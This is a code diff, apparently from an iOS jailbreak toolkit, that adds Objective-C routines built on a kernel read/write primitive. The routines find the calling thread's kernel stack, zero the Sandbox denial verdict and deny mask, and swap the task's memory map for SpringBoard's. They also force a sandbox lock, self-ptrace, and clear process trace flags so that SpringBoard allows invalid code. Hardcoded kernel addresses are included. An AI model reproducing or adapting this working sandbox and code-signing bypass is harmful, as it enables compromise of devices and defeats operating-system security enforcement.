@@ -1558,6 +1558,295 @@ BOOL TCExecTracerAttachProbe(pid_t tracerPid, NSString **summary,
     return YES;
 }
 
+typedef struct {
+    uint64_t targetThread;
+    uint64_t lockAddr;
+    uint64_t msgAddr;
+    uint64_t slide;
+    volatile int finished;
+    volatile int patched;
+} EPSelfStackCtx;
+
+/* Park our thread inside the Sandbox evaluator's reporting path (by holding
+ * the sandbox duplicate-report lock) and zero the denial verdict word at
+ * caller_sp+0x18 (saved-LR slot + 0x20) plus the args deny mask (+0xa0). The
+ * same stack geometry was proven for the sandbox mach-trap filter path. */
+static void *EPSelfStackHelper(void *arg) {
+    EPSelfStackCtx *ctx = (EPSelfStackCtx *)arg;
+    TCKernel *kernel = TCKernel.shared;
+    uint64_t cands[4] = {
+        0xfffffe000a856c48ULL + ctx->slide,
+        0xfffffe000a857e90ULL + ctx->slide,
+        0xfffffe000a86689cULL + ctx->slide,
+        0xfffffe000a86fdf4ULL + ctx->slide
+    };
+    BOOL patched = NO;
+    unsigned attempts = 0;
+    uint8_t *buf = malloc(0x4000);
+    if (buf) {
+        for (int attempt = 0; attempt < 1200 && !patched && !ctx->finished;
+             ++attempt) {
+            attempts++;
+            usleep(2000);
+            uint64_t ksRaw = 0, kspRaw = 0;
+            if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) continue;
+            uint64_t kstack = EPNormalizePointer(ksRaw);
+            if (!EPIsKernelPointer(kstack) ||
+                !EPRead(kernel, kstack + 0x60, &kspRaw, 8)) continue;
+            uint64_t ksp = EPNormalizePointer(kspRaw);
+            if (!EPIsKernelPointer(ksp)) continue;
+            uint64_t base = ksp & ~0x3fffULL;
+            BOOL readOK = YES;
+            for (size_t off = 0; off < 0x4000; off += 0x1000) {
+                if (!EPRead(kernel, base + off, buf + off, 0x1000)) {
+                    readOK = NO;
+                    break;
+                }
+            }
+            if (!readOK) continue;
+            const uint64_t *words = (const uint64_t *)buf;
+            uint64_t slot = 0, lrRaw = 0;
+            int which = -1;
+            for (size_t i = 0; i < 0x4000 / 8; ++i) {
+                uint64_t vRaw = words[i];
+                uint64_t v = EPNormalizePointer(vRaw);
+                int jhit = -1;
+                for (int j = 0; j < 4; ++j) {
+                    if (v == EPNormalizePointer(cands[j])) {
+                        jhit = j;
+                        break;
+                    }
+                }
+                if (jhit < 0) continue;
+                uint64_t s = base + (uint64_t)i * 8;
+                if (s <= ksp || s - ksp >= 0x3000) continue;
+                slot = s;
+                lrRaw = vRaw;
+                which = jhit;
+                break;
+            }
+            if (!slot) continue;
+            uint64_t lr1 = 0, lr2 = 0, kspRaw2 = 0;
+            (void)EPRead(kernel, slot, &lr1, 8);
+            usleep(10000);
+            (void)EPRead(kernel, kstack + 0x60, &kspRaw2, 8);
+            (void)EPRead(kernel, slot, &lr2, 8);
+            if (lr1 != lr2 || EPNormalizePointer(kspRaw2) != ksp) continue;
+            uint64_t resultAddr = slot + 0x20;
+            uint64_t savedX19 = 0;
+            (void)EPRead(kernel, slot - 0x10, &savedX19, 8);
+            uint64_t argsPtr = EPNormalizePointer(savedX19);
+            uint64_t denyAddr = 0, denyBefore = 0, denyAfter = ~0ULL;
+            if (EPIsKernelPointer(argsPtr) &&
+                (argsPtr & 0x3fffULL) + 0xa8 <= 0x4000) {
+                denyAddr = argsPtr + 0xa0;
+                (void)EPRead(kernel, denyAddr, &denyBefore, 4);
+            }
+            uint64_t resBefore = 0, resAfter = ~0ULL;
+            (void)EPRead(kernel, resultAddr, &resBefore, 8);
+            uint64_t zero = 0;
+            BOOL wroteRes = [kernel writeBuffer:resultAddr input:&zero size:8];
+            (void)EPRead(kernel, resultAddr, &resAfter, 8);
+            BOOL wroteDeny = NO;
+            if (denyAddr && (uint32_t)denyBefore != 0) {
+                uint32_t z32 = 0;
+                wroteDeny = [kernel writeBuffer:denyAddr input:&z32 size:4];
+                (void)EPRead(kernel, denyAddr, &denyAfter, 4);
+            } else {
+                denyAfter = denyBefore;
+            }
+            patched = YES;
+            ctx->patched = 1;
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPSELF hit attempt=%u idx=%d lrRaw=0x%llx slot=0x%llx "
+                @"ksp=0x%llx resBefore=0x%llx resAfter=0x%llx wroteRes=%d "
+                @"args=0x%llx denyBefore=0x%llx denyAfter=0x%llx wroteDeny=%d",
+                attempts, which, (unsigned long long)lrRaw,
+                (unsigned long long)slot, (unsigned long long)ksp,
+                (unsigned long long)resBefore, (unsigned long long)resAfter,
+                wroteRes, (unsigned long long)argsPtr,
+                (unsigned long long)denyBefore,
+                (unsigned long long)denyAfter, wroteDeny]);
+        }
+    }
+    if (buf) free(buf);
+    if (!patched) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPSELF nohit attempts=%u finished=%d",
+            attempts, ctx->finished]);
+    }
+    {
+        uint64_t zero = 0;
+        (void)[kernel writeBuffer:ctx->msgAddr input:&zero size:8];
+        uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
+        uint32_t cleared = lw & ~0x10000u;
+        (void)[kernel writeBuffer:ctx->lockAddr + 8 input:&cleared size:4];
+        uint32_t back = [kernel read32OrZero:ctx->lockAddr + 8];
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPSELF unlock lw=0x%x -> 0x%x back=0x%x patched=%d",
+            lw, cleared, back, patched]);
+    }
+    return NULL;
+}
+
+BOOL TCExecSelfTraceAttachProbe(NSString **summary, NSError **error) {
+    TCKernel *kernel = TCKernel.shared;
+    if (!kernel.ready) {
+        if (error) *error = EPError(201, @"KRW is not ready");
+        return NO;
+    }
+    TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
+    TCProcessInfo *sb = [TCProcess.shared processNamed:@"SpringBoard"];
+    if (!selfInfo.procAddress || !sb.procAddress) {
+        if (error) *error = EPError(202, @"proc lookup failed");
+        return NO;
+    }
+    const KRWDuoRemoteCallOffsets *duoOff =
+        KRWDuoRemoteCallOffsetsForCurrentTarget();
+    if (!duoOff) {
+        if (error) *error = EPError(203, @"duo offsets unavailable");
+        return NO;
+    }
+    uint64_t selfProc = selfInfo.procAddress, sbProc = sb.procAddress;
+    uint64_t selfTask = EPTaskForProc(kernel, selfProc, NULL);
+    uint64_t selfMap = selfTask ? EPMapForTask(kernel, selfTask) : 0;
+    uint64_t sbTask = EPTaskForProc(kernel, sbProc, NULL);
+    uint64_t sbMap = sbTask ? EPMapForTask(kernel, sbTask) : 0;
+    if (!selfTask || !selfMap || !sbTask || !sbMap) {
+        if (error) *error = EPError(204, @"task/map resolution failed");
+        return NO;
+    }
+    if (!gEPLFlagOffset) (void)EPEnsureLPPWait(kernel, selfProc);
+    uint32_t lflagOff = gEPLFlagOffset;
+    if (!lflagOff) {
+        if (error) *error = EPError(205, @"lflag offset unknown");
+        return NO;
+    }
+    /* Resolve our own kernel thread via mach_thread_self -> ipc port. */
+    mach_port_t myMach = mach_thread_self();
+    uint64_t myThr = 0, space = 0, rawTable = 0;
+    if (EPRead(kernel, selfTask + duoOff->task_itk_space, &space, 8)) {
+        space = EPNormalizePointer(space);
+        if (EPIsKernelPointer(space) &&
+            EPRead(kernel, space + duoOff->ipc_space_table, &rawTable, 8)) {
+            uint64_t v = rawTable & 0x3ffffffffffULL;
+            if ((v & 0x20000000000ULL) == 0 && v) {
+                v = (v & ~0x3fffULL & ~0x20000000000ULL) |
+                    0x20000000000ULL;
+            } else {
+                v &= ~0x1fULL;
+            }
+            uint64_t table = EPNormalizePointer(v);
+            if (EPIsKernelPointer(table)) {
+                uint64_t entry = table +
+                    ((uint64_t)myMach >> 8) * duoOff->ipc_entry_size;
+                uint64_t rawPort = 0;
+                if (EPRead(kernel, entry + duoOff->ipc_entry_object,
+                           &rawPort, 8)) {
+                    uint64_t port = EPNormalizePointer(rawPort);
+                    uint64_t rawKobj = 0;
+                    if (EPIsKernelPointer(port) &&
+                        EPRead(kernel, port + duoOff->ipc_port_kobject,
+                               &rawKobj, 8)) {
+                        myThr = EPNormalizePointer(rawKobj);
+                    }
+                }
+            }
+        }
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSELF begin myMach=%u myThr=0x%llx selfProc=0x%llx selfTask=0x%llx "
+        @"selfMap=0x%llx sbMap=0x%llx",
+        (unsigned)myMach, (unsigned long long)myThr,
+        (unsigned long long)selfProc, (unsigned long long)selfTask,
+        (unsigned long long)selfMap, (unsigned long long)sbMap]);
+    if (!EPIsKernelPointer(myThr)) {
+        if (error) *error = EPError(206, @"self kernel thread not resolved");
+        return NO;
+    }
+
+    uint64_t zero = 0;
+    BOOL sw = [kernel writeBuffer:selfTask + EPTaskMapOffset
+                            input:&sbMap size:8];
+    uint64_t mapBack = 0;
+    (void)EPRead(kernel, selfTask + EPTaskMapOffset, &mapBack, 8);
+    sw = sw && mapBack == sbMap;
+    if (!sw) {
+        (void)[kernel writeBuffer:selfTask + EPTaskMapOffset
+                            input:&selfMap size:8];
+        if (error) *error = EPError(207, @"task->map swap failed");
+        return NO;
+    }
+    uint64_t lockAddr = 0xfffffe000b855000ULL + kernel.kernelSlide;
+    uint64_t msgAddr = lockAddr + 0x20;
+    uint32_t lw = [kernel read32OrZero:lockAddr + 8];
+    uint32_t nw = lw | 0x00410000u;
+    (void)[kernel writeBuffer:msgAddr input:&zero size:8];
+    BOOL lwrote = [kernel writeBuffer:lockAddr + 8 input:&nw size:4];
+    uint32_t lback = [kernel read32OrZero:lockAddr + 8];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSELF lock addr=0x%llx msg=0x%llx lw=0x%x nw=0x%x wrote=%d back=0x%x",
+        (unsigned long long)lockAddr, (unsigned long long)msgAddr,
+        lw, nw, lwrote, lback]);
+
+    EPSelfStackCtx ctx;
+    memset(&ctx, 0, sizeof(ctx));
+    ctx.targetThread = myThr;
+    ctx.lockAddr = lockAddr;
+    ctx.msgAddr = msgAddr;
+    ctx.slide = kernel.kernelSlide;
+    pthread_t helper;
+    int pr = pthread_create(&helper, NULL, EPSelfStackHelper, &ctx);
+    if (pr != 0) {
+        (void)[kernel writeBuffer:lockAddr + 8 input:&lw size:4];
+        (void)[kernel writeBuffer:selfTask + EPTaskMapOffset
+                            input:&selfMap size:8];
+        if (error) *error = EPError(208, @"helper pthread_create failed");
+        return NO;
+    }
+    usleep(15000);
+    uint32_t lfBefore = [kernel read32OrZero:selfProc + lflagOff];
+    EPMsgbuf mbPre = EPMsgbufSnapshot(kernel);
+    errno = 0;
+    int tr = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
+    int te = errno;
+    BOOL rw = [kernel writeBuffer:selfTask + EPTaskMapOffset
+                            input:&selfMap size:8];
+    uint64_t mapAfter = 0;
+    (void)EPRead(kernel, selfTask + EPTaskMapOffset, &mapAfter, 8);
+    rw = rw && mapAfter == selfMap;
+    ctx.finished = 1;
+    pthread_join(helper, NULL);
+    EPLogMsgbufDelta(kernel, mbPre, @"EPSELF_PTRACE");
+    uint64_t allows = 0;
+    BOOL allowsOK = EPReadProcTXMAllows(kernel, sbProc, &allows);
+    uint32_t lfNow = [kernel read32OrZero:selfProc + lflagOff];
+    uint32_t lfClear = lfNow & ~(EP_P_LPPWAIT | EP_P_LTRACED |
+                                 EP_P_LSIGEXC);
+    if (lfClear != lfNow)
+        (void)[kernel writeBuffer:selfProc + lflagOff input:&lfClear size:4];
+    uint32_t lfFinal = [kernel read32OrZero:selfProc + lflagOff];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSELF done ptrace=%d errno=%d patched=%d lfBefore=0x%x lfNow=0x%x "
+        @"lfFinal=0x%x mapRestored=%d sbAllows=0x%llx bit0=%llu",
+        tr, te, ctx.patched, lfBefore, lfNow, lfFinal, rw,
+        (unsigned long long)allows, (unsigned long long)(allows & 1)]);
+    if (!rw) {
+        if (error) *error = EPError(209, @"task->map restore failed");
+        return NO;
+    }
+    if (!allowsOK || (allows & 1) == 0) {
+        if (error) *error = EPError(210, [NSString stringWithFormat:
+            @"SpringBoard allowsInvalidCode not set (ptrace=%d errno=%d allows=0x%llx)",
+            tr, te, (unsigned long long)allows]);
+        return NO;
+    }
+    if (summary) *summary = [NSString stringWithFormat:
+        @"selfTrace=%d sbAllows=0x%llx patched=%d",
+        tr, (unsigned long long)allows, ctx.patched];
+    return YES;
+}
+
 static void *EPExceptionWaiterThread(void *arg) {
     mach_port_t port = (mach_port_t)(uintptr_t)arg;
     for (int i = 0; i < 200; ++i) {
